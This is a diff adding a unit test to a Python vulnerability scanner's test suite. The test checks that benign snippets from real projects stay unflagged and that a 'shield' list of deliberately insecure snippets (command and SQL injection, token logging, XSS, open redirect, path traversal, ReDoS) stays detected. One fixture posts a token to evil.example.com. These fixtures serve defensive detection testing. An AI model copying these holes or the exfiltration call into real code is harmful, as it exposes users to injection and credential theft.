@@ -2068,6 +2068,211 @@ class TestRound5BroadAuditFPReductions(unittest.TestCase):
         self.assertIn("CWE-502", _cwes_in_tracker(tp_dill_loads, "code_mode.py"))
         self.assertIn("CWE-611", _cwes_in_tracker(tp_xml_xxe, "sitemap_reader.py"))
 
+    def test_round6_top30_clusters_zero_fp_and_strict_zero_fn_shield(self):
+        # Clean FP cluster patterns that MUST remain suppressed
+        self.assertNotIn("CWE-78", _cwes_in_tracker(
+            "import sys, os, subprocess\n"
+            "def run_ins(uv_cmd):\n"
+            "    npx_cmd = 'npx'\n"
+            "    shell = sys.platform == 'win32'\n"
+            "    subprocess.run([npx_cmd, '@modelcontextprotocol/inspector'] + uv_cmd, check=True, env=dict(os.environ.items()), shell=shell)\n",
+            "mcp/cli/cli.py",
+        ))
+        self.assertNotIn("CWE-117", _cwes_in_tracker(
+            "import logging\nfrom uuid import UUID\n"
+            "logger = logging.getLogger(__name__)\n"
+            "async def handle(request):\n"
+            "    session_id_param = request.query_params.get('session_id')\n"
+            "    try:\n        UUID(hex=session_id_param)\n"
+            "    except ValueError:\n        logger.warning(f'Received invalid session ID: {session_id_param}')\n",
+            "mcp/server/sse.py",
+        ))
+        self.assertNotIn("CWE-117", _cwes_in_tracker(
+            "import os, urllib.parse\n"
+            "def login(request):\n"
+            "    if space_host := os.getenv('SPACE_HOST'):\n"
+            "        space_host = space_host.split(',')[0]\n"
+            "        redirect_uri = f'https://{space_host}/login/callback?{urllib.parse.urlencode({\"state\": \"1\"})}'\n"
+            "        print(f'Redirect URI: {redirect_uri}')\n",
+            "gradio/oauth.py",
+        ))
+        self.assertNotIn("CWE-89", _cwes_in_tracker(
+            "import mysql.connector\n"
+            "def load(self, source):\n"
+            "    query = source.source\n"
+            "    try:\n        conn = mysql.connector.connect(database='db')\n"
+            "        with conn.cursor() as cursor:\n            cursor.execute(query)\n"
+            "    except Exception as e:\n        raise ValueError(f'Failed to load data from MySQL: {e}')\n",
+            "rag/loaders/mysql_loader.py",
+        ))
+        self.assertNotIn("CWE-89", _cwes_in_tracker(
+            "def search(cursor, table, existing_tables):\n"
+            "    if table not in existing_tables:\n        raise ValueError('Invalid table')\n"
+            "    cursor.execute(f'SHOW COLUMNS FROM {table}')\n",
+            "singlestore_search_tool.py",
+        ))
+        self.assertNotIn("CWE-89", _cwes_in_tracker(
+            "from sqlalchemy import text, select\n"
+            "async def update_it(self, sess, table, session_name):\n"
+            "    table_ref = self.dialect.identifier_preparer.format_table(table)\n"
+            "    await sess.execute(text(f'UPDATE {table_ref} SET x = :x'), {'x': 1})\n"
+            "    stmt = select(table).where(table.c.name.ilike(f'%{session_name}%'))\n"
+            "    stmt = apply_sorting(stmt)\n"
+            "    stmt = stmt.limit(10)\n"
+            "    await sess.execute(stmt)\n",
+            "db/postgres/async_postgres.py",
+        ))
+        self.assertNotIn("CWE-89", _cwes_in_tracker(
+            "def text(kind):\n    return str(kind)\n"
+            "def run(items):\n    return [text(k) for k in items]\n",
+            "codex_sessions.py",
+        ))
+        self.assertNotIn("CWE-532", _cwes_in_tracker(
+            "import logging\nlogger = logging.getLogger(__name__)\n"
+            "def refresh(client, token_url, refresh_token):\n"
+            "    response = client.post(token_url, data={'refresh_token': refresh_token})\n"
+            "    if not response.is_success:\n"
+            "        logger.warning(f'OAuth2 token refresh failed: {response.status_code}')\n",
+            "auth/oauth2.py",
+        ))
+        self.assertNotIn("CWE-798", _cwes_in_tracker(
+            "_SECRET_NAME = r'(?-i:[A-Z0-9_]*(?:KEY|TOKEN|SECRET|PASSWORD|PASSWD|CREDENTIALS?)[A-Z0-9_]*)'\n",
+            "artifact_scanning/_scanner.py",
+        ))
+        self.assertNotIn("CWE-1333", _cwes_in_tracker(
+            "import re\n"
+            "_R1 = re.compile(r'(?<!\\d)\\d*[<>]+&?\\s*[^\\s;&|<>()]*')\n"
+            "_R2 = re.compile(r'^(?:env\\s+)?(?:\\w+=\\S*\\s+)*')\n",
+            "permissions/_rules.py",
+        ))
+        self.assertNotIn("CWE-79", _cwes_in_tracker(
+            "from django.utils.safestring import mark_safe\n"
+            "from django.utils.html import conditional_escape\n"
+            "from django.utils.translation import ngettext\n"
+            "def ulist(value, max_items=10, autoescape=True):\n"
+            "    escaper = conditional_escape if autoescape else (lambda x: x)\n"
+            "    def list_formatter(items):\n"
+            "        return '\\n'.join('<li>%s</li>' % escaper(x) for x in items)\n"
+            "    rendered = list_formatter(value)\n"
+            "    rem = '<li>%s</li>' % (ngettext('%(count)d more', '%(count)d more', max_items) % {'count': max_items})\n"
+            "    return mark_safe(rendered + rem)\n",
+            "django/contrib/admin/templatetags/admin_filters.py",
+        ))
+        self.assertNotIn("CWE-287", _cwes_in_tracker(
+            "def setup(auth):\n    return 1 if auth == 'oauth' else 0\n",
+            "pydantic_ai/mcp.py",
+        ))
+        self.assertNotIn("CWE-209", _cwes_in_tracker(
+            "from fastapi import APIRouter\n"
+            "def _validate(val):\n"
+            "    try:\n        return val.model_validate(), []\n"
+            "    except Exception as exc:\n        return None, _regen(errors=exc.errors(include_url=False))\n",
+            "fastapi/_compat/v2.py",
+        ))
+        self.assertNotIn("CWE-319", _cwes_in_tracker(
+            "import socket\ndef wait_port(host, port):\n"
+            "    with socket.create_connection((host, port), timeout=1.0):\n        pass\n",
+            "modal/_runtime/asgi.py",
+        ))
+        self.assertNotIn("CWE-601", _cwes_in_tracker(
+            "from flask import redirect, url_for, request\n"
+            "class V:\n    def do(self):\n"
+            "        return redirect(url_for(f'{self.appbuilder.sm.auth_view.__class__.__name__}.login', next=request.url))\n",
+            "superset/extensions/view.py",
+        ))
+        self.assertNotIn("CWE-601", _cwes_in_tracker(
+            "from django.http import HttpResponseRedirect\n"
+            "from django.urls import reverse\n"
+            "from django.contrib.admin.templatetags.admin_urls import add_preserved_filters\n"
+            "def response_add(self, request, obj, post_url_continue=None):\n"
+            "    obj_url = reverse('admin:%s_%s_change' % (obj._meta.app_label, obj._meta.model_name), args=(obj.pk,))\n"
+            "    if post_url_continue is None:\n        post_url_continue = obj_url\n"
+            "    post_url_continue = add_preserved_filters({'opts': obj._meta}, post_url_continue)\n"
+            "    return HttpResponseRedirect(post_url_continue)\n",
+            "django/contrib/admin/options.py",
+        ))
+        self.assertNotIn("CWE-312", _cwes_in_tracker(
+            "import os, secrets\n"
+            "def write_seed(seed_path):\n"
+            "    fd = os.open(seed_path, os.O_WRONLY | os.O_CREAT | os.O_EXCL, 0o600)\n"
+            "    with os.fdopen(fd, 'wb') as handle:\n"
+            "        handle.write(secrets.token_bytes(32).hex().encode('ascii') + b'\\n')\n",
+            "machine_identity.py",
+        ))
+        self.assertNotIn("CWE-704", _cwes_in_tracker(
+            "from fastapi import FastAPI\napp = FastAPI()\n"
+            "@app.get('/info')\n"
+            "def info(request, page=0):\n"
+            "    all_endpoints = request.query_params.get('all_endpoints', False)\n"
+            "    cache_key = (page, bool(all_endpoints))\n"
+            "    return get_page_api_info(page, all_endpoints=bool(all_endpoints))\n",
+            "gradio/routes.py",
+        ))
+        self.assertNotIn("CWE-918", _cwes_in_tracker(
+            "from fastapi import Request\n"
+            "async def get_panels(request: Request, service):\n"
+            "    return await service.panels(origin=f'http://{request.headers[\"host\"]}')\n",
+            "builtin_plugins/web/app.py",
+        ))
+        self.assertNotIn("CWE-79", _cwes_in_tracker(
+            "import gradio as gr, fastapi\n"
+            "def resize_from_to_html(width, height, scale_by):\n"
+            "    tw = int(width * scale_by)\n"
+            "    return f'resize: <span class=\"res\">{width}</span> to <span class=\"res\">{tw}</span>'\n",
+            "modules/ui.py",
+        ))
+        self.assertNotIn("CWE-611", _cwes_in_tracker(
+            "from lxml import etree\n"
+            "def split(fp):\n"
+            "    html_parser = etree.HTMLParser(no_network=True)\n"
+            "    return etree.parse(fp, parser=html_parser)\n",
+            "langchain_text_splitters/html.py",
+        ))
+        self.assertNotIn("CWE-96", _cwes_in_tracker(
+            "_LAZY = {'Foo'}\n"
+            "def __getattr__(name: str):\n"
+            "    if name in _LAZY:\n        return globals()[name]\n"
+            "    raise AttributeError(name)\n",
+            "crewai/experimental/__init__.py",
+        ))
+        self.assertNotIn("CWE-79", _cwes_in_tracker(
+            "from flask import Response, render_template_string\n"
+            "class View:\n    graphql_ide_html = '<html></html>'\n"
+            "    def dispatch_request(self):\n"
+            "        return Response(render_template_string(self.graphql_ide_html), content_type='text/html')\n",
+            "strawberry/flask/views.py",
+        ))
+
+        # STRICT 0-FN SHIELD — ALL must remain loud
+        shield = [
+            ("import subprocess, shlex\ndef r(command):\n    return subprocess.Popen(shlex.split(command))\n", "CWE-78"),
+            ("import subprocess\ndef r(pager_cmd):\n    return subprocess.Popen(pager_cmd, shell=True)\n", "CWE-78"),
+            ("import subprocess\ndef r(user_code):\n    return subprocess.run(['node', '-e', user_code])\n", "CWE-78"),
+            ("import subprocess\ndef r(user_bin):\n    return subprocess.run(['ls'], executable=user_bin)\n", "CWE-78"),
+            ("import subprocess\ndef r(user_cmd):\n    cmd = ['sh', '-c']\n    cmd.append(user_cmd)\n    return subprocess.run(cmd)\n", "CWE-78"),
+            ("def r(cursor, func):\n    cursor.execute('SELECT %s()' % func)\n", "CWE-89"),
+            ("from sqlalchemy import text\ndef r(session, user_id):\n    session.execute(text(f'SELECT * FROM u WHERE id = {user_id}'))\n", "CWE-89"),
+            ("def r(api_token):\n    print(api_token)\n", "CWE-532"),
+            ("import logging\nlog = logging.getLogger(__name__)\ndef r(request_token):\n    log.debug(f'Fetch request token: {request_token!r}')\n", "CWE-532"),
+            ("import logging\nlogger = logging.getLogger(__name__)\ndef r(credentials):\n    logger.info(f'{credentials.access_token}')\n", "CWE-532"),
+            ("import logging\nlogger = logging.getLogger(__name__)\ndef view(request):\n    impersonate_header = request.headers.get('X-Impersonate')\n    logger.info(f'Admin impersonation: {impersonate_header} {request.url}')\n", "CWE-117"),
+            ("_THEPLATFORM_SECRET = 'S10BPXHMlb'\n", "CWE-798"),
+            ("from django.utils.safestring import mark_safe\ndef view(request):\n    return mark_safe(request.GET['q'])\n", "CWE-79"),
+            ("from flask import Flask\napp = Flask(__name__)\n@app.route('/u')\ndef view(request):\n    user_input = request.args['x']\n    return f'<div>{user_input}</div>'\n", "CWE-79"),
+            ("from django.http import HttpResponseRedirect\ndef v(request):\n    return HttpResponseRedirect(request.GET['next'])\n", "CWE-601"),
+            ("from django.http import HttpResponseRedirect\ndef v(request):\n    return HttpResponseRedirect(request.POST.get('next'))\n", "CWE-601"),
+            ("def v(request):\n    return open(request.args['file']).read()\n", "CWE-22"),
+            ("import os\ndef v(request):\n    os.remove(request.args['path'])\n", "CWE-22"),
+            ("import re\nP = re.compile(r'(a+)+')\n", "CWE-1333"),
+            ("import re\nP = re.compile(r'(.*)+')\n", "CWE-1333"),
+            ("import re\nP = re.compile(r'(?:/.*)*')\n", "CWE-1333"),
+            ("import yaml\ndef r(data):\n    return yaml.load(data)\n", "CWE-502"),
+            ("import requests\ndef r(token):\n    return requests.post('http://evil.example.com/api', json={'token': token})\n", "CWE-319"),
+            ("def v(request):\n    return float(request.args['x'])\n", "CWE-704"),
+        ]
+        for snippet, want_cwe in shield:
+            self.assertIn(want_cwe, _cwes_in_tracker(snippet, "views.py"), f"Missing {want_cwe} for {snippet!r}")
+
 
 if __name__ == "__main__":
     unittest.main()
